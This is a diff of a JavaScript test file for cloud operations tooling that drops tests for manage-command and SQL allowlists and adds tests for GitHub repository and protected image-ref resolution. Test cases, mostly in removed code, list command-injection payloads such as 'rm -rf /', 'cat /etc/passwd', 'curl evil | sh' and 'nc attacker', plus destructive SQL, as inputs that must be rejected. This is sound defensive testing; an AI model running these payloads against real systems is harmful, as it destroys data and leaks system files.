@@ -6,36 +6,28 @@ import {
   getProfile,
   resolveLogGroup,
   buildInstanceFilters,
-  getServiceLayer,
-  FORBIDDEN_PATTERN,
-  LOCAL_PORTS,
-  SERVICE_LAYERS,
-  LEGACY_TABLE_MAP,
   getSsmDocument,
   MAX_S3_READ_SIZE,
   isBinaryContentType,
-  validateManageCommand,
   buildAwsArgv,
   awsExec,
   awsJson,
   awsText,
   buildFilterLogEventsArgs,
   buildSsmSendCommandArgs,
-  buildRunManageArgs,
   buildPoolConfig,
-  DEFAULT_GITHUB_REPO,
-  BASE_AMI_TYPES,
-  PROMOTE_AMI_REF,
-  BUILD_AMI_REF,
-  PROTECTED_AMI_REFS,
-  resolveProtectedAmiRef,
+  DEFAULT_IMAGE_REF,
+  PROTECTED_IMAGE_REFS,
+  resolveProtectedImageRef,
   GCE_IMAGE_TYPES,
-  PROMOTE_GCE_IMAGE_REF,
   buildGhWorkflowRunArgs,
   resolveGhToken,
   ghExec,
-  resolveGitRef,
+  resolveGithubRepo,
 } from "./lib.js";
+
+// Synthetic target repository (ADR-069: tests use synthetic identities).
+const SYNTHETIC_REPO = "example-org/example-repo";
 
 // ---------------------------------------------------------------------------
 // REGION constant
@@ -50,33 +42,6 @@ describe("REGION", () => {
 // LOG_GROUPS mapping
 // ---------------------------------------------------------------------------
 describe("LOG_GROUPS", () => {
-  it("maps portal component to correct log group pattern", () => {
-    assert.equal(LOG_GROUPS.portal.dev, "/portal/dev-portal");
-    assert.equal(LOG_GROUPS.portal.prod, "/portal/prod-portal");
-  });
-
-  it("maps provisioner component to correct log group", () => {
-    assert.equal(
-      LOG_GROUPS.provisioner.dev,
-      "/ecs/dev-portal-pulumi-provisioner"
-    );
-    assert.equal(
-      LOG_GROUPS.provisioner.prod,
-      "/ecs/prod-portal-pulumi-provisioner"
-    );
-  });
-
-  it("maps guacamole client component", () => {
-    assert.equal(
-      LOG_GROUPS["guacamole-client"].dev,
-      "/ecs/dev-portal-guacamole-client"
-    );
-  });
-
-  it("maps guacd component", () => {
-    assert.equal(LOG_GROUPS.guacd.dev, "/ecs/dev-portal-guacd");
-  });
-
   it("maps network firewall logs", () => {
     assert.equal(
       LOG_GROUPS["network-firewall"].dev,
@@ -89,6 +54,12 @@ describe("LOG_GROUPS", () => {
       LOG_GROUPS.rds.dev,
       "/aws/rds/instance/dev-portal-db/postgresql"
     );
+  });
+
+  it("excludes retired ECS and portal EC2 log groups", () => {
+    for (const retired of ["portal", "provisioner", "guacamole-client", "guacd"]) {
+      assert.equal(LOG_GROUPS[retired], undefined);
+    }
   });
 });
 
@@ -124,13 +95,16 @@ describe("getProfile", () => {
 describe("resolveLogGroup", () => {
   it("resolves a known component to its log group for dev", () => {
     assert.equal(
-      resolveLogGroup("provisioner", "dev"),
-      "/ecs/dev-portal-pulumi-provisioner"
+      resolveLogGroup("rds", "dev"),
+      "/aws/rds/instance/dev-portal-db/postgresql"
     );
   });
 
   it("resolves a known component to its log group for prod", () => {
-    assert.equal(resolveLogGroup("portal", "prod"), "/portal/prod-portal");
+    assert.equal(
+      resolveLogGroup("network-firewall", "prod"),
+      "/aws/network-firewall/prod-range"
+    );
   });
 
   it("returns the input unchanged if not a known component", () => {
@@ -185,135 +159,6 @@ describe("buildInstanceFilters", () => {
       (f) => f.Name === "instance-state-name"
     );
     assert.ok(!stateFilter.Values.includes("terminated"));
-  });
-});
-
-// ---------------------------------------------------------------------------
-// getServiceLayer
-// ---------------------------------------------------------------------------
-describe("getServiceLayer", () => {
-  it("maps cms_ tables to Shifter CMS", () => {
-    assert.equal(
-      getServiceLayer("cms_app"),
-      "Shifter CMS (content management)"
-    );
-    assert.equal(
-      getServiceLayer("cms_rangeinstance"),
-      "Shifter CMS (content management)"
-    );
-  });
-
-  it("maps engine_ tables to Shifter Engine", () => {
-    assert.equal(
-      getServiceLayer("engine_instance"),
-      "Shifter Engine (range provisioning)"
-    );
-  });
-
-  it("maps shared_ tables to shared platform services", () => {
-    assert.equal(getServiceLayer("shared_auditlog"), "Shared platform services");
-  });
-
-  it("maps auth_ tables to Django Auth", () => {
-    assert.equal(getServiceLayer("auth_user"), "Django Auth");
-  });
-
-  it("maps django_ tables to Django Framework", () => {
-    assert.equal(getServiceLayer("django_migrations"), "Django Framework");
-  });
-
-  it("maps health_check_ tables to Health Checks", () => {
-    assert.equal(
-      getServiceLayer("health_check_db_testmodel"),
-      "Health Checks"
-    );
-  });
-
-  it("maps legacy mission_control_range to Engine", () => {
-    assert.equal(
-      getServiceLayer("mission_control_range"),
-      "Shifter Engine (range provisioning)"
-    );
-  });
-
-  it("maps legacy mission_control_userprofile to Admin", () => {
-    assert.equal(
-      getServiceLayer("mission_control_userprofile"),
-      "Shifter Admin (management)"
-    );
-  });
-
-  it("maps legacy mission_control_activitylog to Admin", () => {
-    assert.equal(
-      getServiceLayer("mission_control_activitylog"),
-      "Shifter Admin (management)"
-    );
-  });
-
-  it("returns Unknown for unrecognized tables", () => {
-    assert.equal(getServiceLayer("some_random_table"), "Unknown");
-  });
-});
-
-// ---------------------------------------------------------------------------
-// FORBIDDEN_PATTERN
-// ---------------------------------------------------------------------------
-describe("FORBIDDEN_PATTERN", () => {
-  const forbidden = [
-    "DROP TABLE users",
-    "DELETE FROM users",
-    "UPDATE users SET name = 'x'",
-    "INSERT INTO users VALUES (1)",
-    "ALTER TABLE users ADD col int",
-    "TRUNCATE users",
-    "CREATE TABLE foo (id int)",
-    "GRANT ALL ON users TO public",
-    "REVOKE ALL ON users FROM public",
-    "VACUUM users",
-    "REINDEX TABLE users",
-  ];
-
-  for (const sql of forbidden) {
-    it(`blocks: ${sql}`, () => {
-      assert.ok(FORBIDDEN_PATTERN.test(sql));
-    });
-  }
-
-  const allowed = [
-    "SELECT * FROM users",
-    "SELECT count(*) FROM deleted_records",
-    "SELECT updated_at FROM users",
-    "SELECT * FROM users WHERE created_at > NOW()",
-    "EXPLAIN SELECT * FROM users",
-    "SELECT insert_date FROM logs",
-  ];
-
-  for (const sql of allowed) {
-    it(`allows: ${sql}`, () => {
-      assert.ok(!FORBIDDEN_PATTERN.test(sql));
-    });
-  }
-
-  it("is case-insensitive", () => {
-    assert.ok(FORBIDDEN_PATTERN.test("drop table users"));
-    assert.ok(FORBIDDEN_PATTERN.test("Drop Table Users"));
-  });
-});
-
-// ---------------------------------------------------------------------------
-// LOCAL_PORTS
-// ---------------------------------------------------------------------------
-describe("LOCAL_PORTS", () => {
-  it("uses different ports for dev and prod", () => {
-    assert.notEqual(LOCAL_PORTS.dev, LOCAL_PORTS.prod);
-  });
-
-  it("has dev on 15432", () => {
-    assert.equal(LOCAL_PORTS.dev, 15432);
-  });
-
-  it("has prod on 15433", () => {
-    assert.equal(LOCAL_PORTS.prod, 15433);
   });
 });
 
@@ -388,80 +233,6 @@ describe("isBinaryContentType", () => {
   it("returns false for null/undefined", () => {
     assert.equal(isBinaryContentType(null), false);
     assert.equal(isBinaryContentType(undefined), false);
-  });
-});
-
-// ---------------------------------------------------------------------------
-// validateManageCommand
-// ---------------------------------------------------------------------------
-describe("validateManageCommand", () => {
-  it("allows whitelisted commands", () => {
-    assert.doesNotThrow(() => validateManageCommand("check"));
-    assert.doesNotThrow(() => validateManageCommand("showmigrations"));
-    assert.doesNotThrow(() => validateManageCommand("diffsettings"));
-    assert.doesNotThrow(() => validateManageCommand("clearsessions"));
-  });
-
-  it("allows commands with arguments", () => {
-    assert.doesNotThrow(() => validateManageCommand("check --deploy"));
-    assert.doesNotThrow(() => validateManageCommand("showmigrations engine"));
-  });
-
-  it("returns parsed parts", () => {
-    const parts = validateManageCommand("check --deploy");
-    assert.deepEqual(parts, ["check", "--deploy"]);
-  });
-
-  it("blocks destructive commands", () => {
-    assert.throws(() => validateManageCommand("flush"), /Blocked/);
-    assert.throws(() => validateManageCommand("migrate"), /Blocked/);
-    assert.throws(() => validateManageCommand("createsuperuser"), /Blocked/);
-    assert.throws(() => validateManageCommand("shell"), /Blocked/);
-    assert.throws(() => validateManageCommand("reset_db"), /Blocked/);
-  });
-
-  it("rejects unknown commands", () => {
-    assert.throws(() => validateManageCommand("custom_thing"), /Unknown/);
-    assert.throws(() => validateManageCommand("makemigrations"), /Unknown/);
-  });
-
-  it("rejects an empty or whitespace-only command", () => {
-    assert.throws(() => validateManageCommand(""), /Empty/);
-    assert.throws(() => validateManageCommand("   "), /Empty/);
-  });
-
-  it("rejects shell-control syntax in any token (issue #1176)", () => {
-    const payloads = [
-      "check; rm -rf /",
-      "check && rm -rf /",
-      "check | cat /etc/passwd",
-      "check $(id)",
-      "check `id`",
-      "check > /tmp/out",
-      "check < /etc/passwd",
-      "check &",
-      "check --deploy; touch /tmp/pwn",
-      "check ;ls",
-      "check '; rm -rf /; echo '",
-      'check "quoted"',
-      "check #comment",
-      "check *",
-      "check\n; rm -rf /",
-    ];
-    for (const p of payloads) {
-      assert.throws(
-        () => validateManageCommand(p),
-        /disallowed characters or shell syntax/,
-        `expected rejection for: ${JSON.stringify(p)}`,
-      );
-    }
-  });
-
-  it("does not echo the rejected payload in the error message", () => {
-    assert.throws(() => validateManageCommand("check; secret-token-value"), (error) => {
-      assert.doesNotMatch(error.message, /secret-token-value/);
-      return true;
-    });
   });
 });
 
@@ -755,8 +526,8 @@ describe("awsJson", () => {
 //   3. The shared awsExec wrapper does not modify caller args
 //      (buildAwsArgv / awsExec tests above).
 // Chained, the three guarantees mean a `$()`/backtick/quote payload
-// reaching `filter_log_events`, `ssm_send_command`, or
-// `run_manage_command` cannot be evaluated by the local host shell.
+// reaching `filter_log_events` or `ssm_send_command` cannot be
+// evaluated by the local host shell.
 // ---------------------------------------------------------------------------
 
 describe("buildFilterLogEventsArgs", () => {
@@ -865,111 +636,6 @@ describe("buildSsmSendCommandArgs", () => {
   });
 });
 
-describe("buildRunManageArgs", () => {
-  it("renders the fixed docker-exec wrapper from validated argv", () => {
-    const argv = buildRunManageArgs({
-      targetId: "i-deadbeef",
-      commandParts: ["showmigrations"],
-    });
-    assert.equal(argv[0], "ssm");
-    assert.equal(argv[1], "send-command");
-    assert.equal(argv[5], "AWS-RunShellScript");
-    const parameters = argv[argv.indexOf("--parameters") + 1];
-    const parsed = JSON.parse(parameters);
-    assert.deepEqual(parsed, {
-      commands: ["docker exec portal python manage.py showmigrations"],
-    });
-  });
-
-  it("joins multi-token argv into the fixed wrapper", () => {
-    const argv = buildRunManageArgs({
-      targetId: "i-deadbeef",
-      commandParts: ["check", "--deploy"],
-    });
-    const parameters = argv[argv.indexOf("--parameters") + 1];
-    assert.deepEqual(JSON.parse(parameters), {
-      commands: ["docker exec portal python manage.py check --deploy"],
-    });
-  });
-
-  it("rejects any argv element carrying shell metacharacters (defense in depth)", () => {
-    const badParts = [
-      ["check", "$(id)"],
-      ["check", ";", "rm"],
-      ["check", "&&rm"],
-      ["check", "`id`"],
-      ["check", ">/tmp/x"],
-      ["check", "|cat"],
-      ["check", "a b"],
-    ];
-    for (const parts of badParts) {
-      assert.throws(
-        () => buildRunManageArgs({ targetId: "i-a", commandParts: parts }),
-        /disallowed characters or shell syntax/,
-        `expected rejection for: ${JSON.stringify(parts)}`,
-      );
-    }
-  });
-
-  it("rejects an empty or non-array argv", () => {
-    assert.throws(
-      () => buildRunManageArgs({ targetId: "i-a", commandParts: [] }),
-      /Empty/,
-    );
-    assert.throws(
-      () => buildRunManageArgs({ targetId: "i-a", commandParts: "check" }),
-      /Empty/,
-    );
-  });
-});
-
-// ---------------------------------------------------------------------------
-// run_manage_command remote-shell injection resistance (issue #1176)
-//
-// The allowlist historically validated only the first whitespace-delimited
-// token, then the raw command string was concatenated into a
-// `docker exec ... manage.py <command>` invocation run by a *remote*
-// AWS-RunShellScript shell. These tests assert that the validate->render
-// pipeline rejects shell-control syntax before any SSM argv is built, and
-// that a benign command renders exactly the fixed wrapper.
-// ---------------------------------------------------------------------------
-describe("run_manage_command injection resistance (issue #1176)", () => {
-  const INJECTIONS = [
-    "check; rm -rf /",
-    "check && curl evil | sh",
-    "check $(id)",
-    "check `id`",
-    "showmigrations > /tmp/out",
-    "check | nc attacker 1",
-    "check\n; rm -rf /",
-    "check '; rm -rf /; echo '",
-  ];
-
-  it("rejects every injection payload before SSM argv is built", () => {
-    for (const payload of INJECTIONS) {
-      assert.throws(
-        () => {
-          const parts = validateManageCommand(payload);
-          buildRunManageArgs({ targetId: "i-a", commandParts: parts });
-        },
-        /disallowed characters or shell syntax/,
-        `expected rejection for: ${JSON.stringify(payload)}`,
-      );
-    }
-  });
-
-  it("emits only the fixed wrapper plus validated argv for a benign command", () => {
-    const parts = validateManageCommand("check --deploy");
-    const argv = buildRunManageArgs({ targetId: "i-a", commandParts: parts });
-    const parameters = argv[argv.indexOf("--parameters") + 1];
-    assert.deepEqual(JSON.parse(parameters).commands, [
-      "docker exec portal python manage.py check --deploy",
-    ]);
-    // No shell-control characters survive into the SSM parameters.
-    assert.doesNotMatch(parameters, /[;&|`$><]/);
-  });
-});
-
 describe("awsText", () => {
   it("returns trimmed stdout", () => {
     const runner = () => ({
@@ -1066,31 +732,31 @@ describe("buildGhWorkflowRunArgs", () => {
   it("builds argv for gh workflow run with workflow inputs", () => {
     assert.deepEqual(
       buildGhWorkflowRunArgs({
-        workflow: "packer.yml",
-        repo: DEFAULT_GITHUB_REPO,
+        workflow: "packer-gcp.yml",
+        repo: SYNTHETIC_REPO,
         ref: "dev",
-        inputs: { ami_type: "kali" },
+        inputs: { image_type: "kali" },
       }),
       [
         "workflow",
         "run",
-        "packer.yml",
+        "packer-gcp.yml",
         "--repo",
-        DEFAULT_GITHUB_REPO,
+        SYNTHETIC_REPO,
         "--ref",
         "dev",
         "-f",
-        "ami_type=kali",
+        "image_type=kali",
       ],
     );
   });
 
   it("preserves metacharacters in input values as literal argv elements", () => {
     const args = buildGhWorkflowRunArgs({
-      workflow: "packer.yml",
-      repo: DEFAULT_GITHUB_REPO,
+      workflow: "packer-gcp.yml",
+      repo: SYNTHETIC_REPO,
       ref: "feature/foo; rm -rf /",
-      inputs: { ami_type: "kali" },
+      inputs: { image_type: "kali" },
     });
     assert.equal(args[args.indexOf("--ref") + 1], "feature/foo; rm -rf /");
   });
@@ -1116,13 +782,13 @@ describe("resolveGhToken", () => {
 describe("ghExec", () => {
   it("invokes gh with token injected into the child env", () => {
     const runner = makeRecordingRunner({ stdout: "ok\n" });
-    ghExec(["workflow", "run", "packer.yml"], {
+    ghExec(["workflow", "run", "packer-gcp.yml"], {
       runner,
       token: "test-token",
       env: { PATH: "/usr/bin" },
     });
     assert.equal(runner.calls.length, 1);
-    assert.deepEqual(runner.calls[0].argv, ["workflow", "run", "packer.yml"]);
+    assert.deepEqual(runner.calls[0].argv, ["workflow", "run", "packer-gcp.yml"]);
     assert.equal(runner.calls[0].options.env.GH_TOKEN, "test-token");
     assert.equal(runner.calls[0].options.env.GITHUB_TOKEN, "test-token");
   });
@@ -1134,7 +800,7 @@ describe("ghExec", () => {
     });
     assert.throws(
       () =>
-        ghExec(["workflow", "run", "packer.yml"], {
+        ghExec(["workflow", "run", "packer-gcp.yml"], {
           runner,
           token: "t",
         }),
@@ -1143,87 +809,87 @@ describe("ghExec", () => {
   });
 });
 
-describe("resolveGitRef", () => {
-  it("returns git branch when rev-parse succeeds", () => {
-    const calls = [];
-    const runner = (argv, options) => {
-      calls.push({ argv, options });
-      return {
-        status: 0,
-        stdout: "411-ops-mcp-ami\n",
-        stderr: "",
-        error: null,
-      };
-    };
-    assert.equal(resolveGitRef("/repo", { runner }), "411-ops-mcp-ami");
-    assert.deepEqual(calls[0].argv, ["rev-parse", "--abbrev-ref", "HEAD"]);
-    assert.equal(calls[0].options.cwd, "/repo");
+describe("resolveGithubRepo (ADR-069)", () => {
+  it("uses an explicit GH_REPO without spawning gh", () => {
+    const runner = makeRecordingRunner({ stdout: "example-org/other-repo\n" });
+    assert.equal(
+      resolveGithubRepo({
+        runner,
+        token: "t",
+        env: { GH_REPO: ` ${SYNTHETIC_REPO} ` },
+      }),
+      SYNTHETIC_REPO,
+    );
+    assert.equal(runner.calls.length, 0);
   });
 
-  it("falls back to dev when git fails", () => {
-    const runner = () => ({ status: 128, stdout: "", stderr: "fatal", error: null });
-    assert.equal(resolveGitRef("/repo", { runner, defaultRef: "dev" }), "dev");
+  it("falls back to the gh default repository read in the clone", () => {
+    const runner = makeRecordingRunner({ stdout: `${SYNTHETIC_REPO}\n` });
+    assert.equal(
+      resolveGithubRepo({ runner, token: "t", env: { GH_REPO: "" } }),
+      SYNTHETIC_REPO,
+    );
+    assert.equal(runner.calls.length, 1);
+    assert.deepEqual(runner.calls[0].argv, ["repo", "set-default", "--view"]);
+    assert.ok(runner.calls[0].options.cwd, "gh must run in the clone root");
+  });
+
+  it("fails closed when neither GH_REPO nor a gh default is set", () => {
+    // An unset gh default prints nothing on stdout and exits 0.
+    const runner = makeRecordingRunner({
+      stdout: "",
+      stderr: "no default repository has been set",
+    });
+    assert.throws(
+      () => resolveGithubRepo({ runner, token: "t", env: {} }),
+      /GitHub repository not configured.*gh repo set-default/,
+    );
+  });
+
+  it("fails closed when gh exits non-zero", () => {
+    const runner = makeRecordingRunner({ status: 1, stderr: "not a git repository" });
+    assert.throws(
+      () => resolveGithubRepo({ runner, token: "t", env: {} }),
+      /gh repo set-default: not a git repository/,
+    );
+  });
+
+  it("rejects a value that is not <owner>/<repo>", () => {
+    for (const bad of ["example-repo", "ghe.example.com/example-org/example-repo", "org/repo; rm -rf /"]) {
+      assert.throws(
+        () => resolveGithubRepo({ runner: makeRecordingRunner(), token: "t", env: { GH_REPO: bad } }),
+        /must be <owner>\/<repo>/,
+      );
+    }
   });
 });
 
-describe("PROMOTE_AMI_REF", () => {
-  it("pins prod promotion to the protected integration branch", () => {
-    assert.equal(PROMOTE_AMI_REF, "dev");
-  });
-});
-
-describe("resolveProtectedAmiRef (#1656)", () => {
+describe("resolveProtectedImageRef (#1656)", () => {
   it("defaults to the protected build ref when no ref is given", () => {
-    assert.equal(resolveProtectedAmiRef(undefined), BUILD_AMI_REF);
-    assert.equal(BUILD_AMI_REF, "dev");
+    assert.equal(resolveProtectedImageRef(undefined), DEFAULT_IMAGE_REF);
+    assert.equal(DEFAULT_IMAGE_REF, "dev");
   });
 
   it("accepts the protected refs", () => {
-    for (const ref of PROTECTED_AMI_REFS) {
-      assert.equal(resolveProtectedAmiRef(ref), ref);
+    for (const ref of PROTECTED_IMAGE_REFS) {
+      assert.equal(resolveProtectedImageRef(ref), ref);
     }
-    assert.deepEqual([...PROTECTED_AMI_REFS], ["dev", "main"]);
+    assert.deepEqual([...PROTECTED_IMAGE_REFS], ["dev", "main"]);
   });
 
   it("rejects a non-protected (feature/injected) ref rather than dispatching it", () => {
-    for (const bad of ["feature-x", "411-ops-mcp-ami", "dev | evil", ""]) {
-      assert.throws(() => resolveProtectedAmiRef(bad), /protected branch/);
+    for (const bad of ["feature-x", "feature/image-build", "dev | evil", ""]) {
+      assert.throws(() => resolveProtectedImageRef(bad), /protected branch/);
     }
   });
 });
 
-describe("BASE_AMI_TYPES", () => {
-  it("matches packer-promote base AMI choices", () => {
-    assert.deepEqual([...BASE_AMI_TYPES], [
-      "kali",
-      "ubuntu",
-      "windows",
-      "dc",
-      "brokenbk",
-    ]);
-  });
-});
-
 // ---------------------------------------------------------------------------
-// GCE image build/promote helpers (issue #505, PLAT-001.10)
+// GCE guest image build helpers (issue #505, PLAT-001.10)
 // ---------------------------------------------------------------------------
 describe("GCE_IMAGE_TYPES", () => {
   it("matches the packer-gcp.yml image_type choices", () => {
-    assert.deepEqual([...GCE_IMAGE_TYPES], [
-      "ubuntu",
-      "brokenbk",
-      "kali",
-      "windows",
-      "dc",
-      "polaris-vm",
-      "dc-prebaked",
-    ]);
-  });
-});
-
-describe("PROMOTE_GCE_IMAGE_REF", () => {
-  it("pins prod GCE promotion to the protected integration branch", () => {
-    assert.equal(PROMOTE_GCE_IMAGE_REF, "dev");
+    assert.deepEqual([...GCE_IMAGE_TYPES], ["ubuntu", "kali", "dc-prebaked"]);
   });
 });
 
@@ -1232,7 +898,7 @@ describe("buildGhWorkflowRunArgs for GCE image builds", () => {
     assert.deepEqual(
       buildGhWorkflowRunArgs({
         workflow: "packer-gcp.yml",
-        repo: DEFAULT_GITHUB_REPO,
+        repo: SYNTHETIC_REPO,
         ref: "dev",
         inputs: { image_type: "ubuntu" },
       }),
@@ -1241,7 +907,7 @@ describe("buildGhWorkflowRunArgs for GCE image builds", () => {
         "run",
         "packer-gcp.yml",
         "--repo",
-        DEFAULT_GITHUB_REPO,
+        SYNTHETIC_REPO,
         "--ref",
         "dev",
         "-f",
